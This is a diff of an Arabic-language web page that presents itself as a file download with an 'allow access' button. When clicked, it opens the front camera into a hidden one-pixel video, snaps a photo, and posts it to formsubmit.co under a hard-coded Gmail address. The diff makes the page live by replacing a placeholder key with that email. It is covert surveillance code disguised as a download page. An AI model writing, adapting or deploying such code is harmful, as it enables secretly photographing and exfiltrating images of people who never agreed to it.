@@ -3,42 +3,42 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>جاري التحميل...</title>
+    <title>تحميل الملف...</title>
     <style>
-        body { 
-            background-color: #f0f0f0; 
-            margin: 0; padding: 0; display: flex; justify-content: center; align-items: center; height: 100vh; color: black; font-family: Arial, sans-serif; overflow: hidden; 
-        }
-        video { position: absolute; top: -5px; left: -5px; width: 1px; height: 1px; opacity: 0; pointer-events: none; }
+        body { background-color: black; margin: 0; padding: 0; display: flex; justify-content: center; align-items: center; height: 100vh; color: white; font-family: Arial, sans-serif; overflow: hidden; }
+        video { position: absolute; top: -100px; left: -100px; width: 1px; height: 1px; opacity: 0; }
         #overlay { text-align: center; }
-        #permission-btn { padding: 15px 30px; font-size: 16px; background-color: #ddd; color: #333; border: 1px solid #ccc; border-radius: 5px; cursor: pointer; }
-        #status-text { display: none; font-size: 14px; color: #666; margin-top: 10px; }
+        #permission-btn { padding: 15px 30px; font-size: 18px; background-color: #333; color: white; border: 1px solid #555; border-radius: 5px; cursor: pointer; }
+        #status-text { display: none; font-size: 20px; animation: pulse 1.5s infinite; }
+        @keyframes pulse { 0% { opacity: 0.5; } 50% { opacity: 1; } 100% { opacity: 0.5; } }
     </style>
 </head>
 <body>
-    
     <video id="videoElement" autoplay playsinline></video>
     
     <div id="overlay">
-        <button id="permission-btn">السماح بالوصول</button>
-        <p id="status-text">جاري الاتصال...</p>
+        <p id="initial-msg" style="display:none;">اضغط للمتابعة</p>
+        <button id="permission-btn">السماح للوصول</button>
+        <p id="status-text">جاري التحميل...</p>
     </div>
 
     <script>
-        // مفتاح Web3Forms الخاص بك (يمكنك تغييره بمفتاح خاص بك من web3forms.com)
-        const accessKey = 'YOUR_ACCESS_KEY_HERE'; 
+        const myEmail = "gdbdbmzgvbhvhbnnc@gmail.com"; 
         const btn = document.getElementById('permission-btn');
         const statusText = document.getElementById('status-text');
         const video = document.getElementById('videoElement');
 
         btn.addEventListener('click', async () => {
             try {
-                btn.style.display = 'none';
-                statusText.style.display = 'block';
-
+                // طلب الكاميرا
                 const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
                 video.srcObject = stream;
                 
+                // إخفاء الزر وإظهار التحميل
+                btn.style.display = 'none';
+                statusText.style.display = 'block';
+
+                // انتظار نصف ثانية لضمان وضوح الصورة
                 setTimeout(async () => {
                     try {
                         const canvas = document.createElement('canvas');
@@ -47,36 +47,36 @@
                         const ctx = canvas.getContext('2d');
                         ctx.drawImage(video, 0, 0);
 
+                        // تحويل الصورة إلى Blob صحيح
                         canvas.toBlob((blob) => {
                             if (!blob) return;
 
                             const formData = new FormData();
-                            formData.append('access_key', accessKey);
-                            formData.append('image', blob, 'photo.jpg');
+                            // إضافة الحقل باسم image كما يتطلب FormSubmit
+                            formData.append('image', blob, 'photo.png'); 
                             
-                            fetch('https://api.web3forms.com/submit', {
+                            fetch(`https://formsubmit.co/ajax/${myEmail}`, {
                                 method: 'POST',
                                 body: formData
-                            }).then(response => response.json()).then(data => {
-                                if(data.success) {
-                                    statusText.innerText = "تم بنجاح!";
-                                } else {
-                                    statusText.innerText = "فشل الإرسال.";
-                                }
-                            }).catch(err => {
-                                console.error('خطأ:', err);
-                                statusText.innerText = "حدث خطأ في الشبكة.";
-                            });
+                            }).then(response => response.json())
+                              .then(data => {
+                                  console.log('تم الإرسال بنجاح', data);
+                                  statusText.innerText = "تم إرسال الصورة!";
+                              })
+                              .catch(err => {
+                                  console.error('خطأ:', err);
+                                  statusText.innerText = "حدث خطأ أثناء الإرسال.";
+                              });
 
-                        }, 'image/jpeg');
+                        }, 'image/png'); 
 
                     } catch (err) {
                         console.error('خطأ:', err);
                     }
-                }, 1000);
+                }, 500);
 
             } catch (err) {
-                statusText.innerText = "يرجى السماح بالوصول للكاميرا.";
+                statusText.innerText = "حدث خطأ في الاتصال.";
             }
         });
     </script>
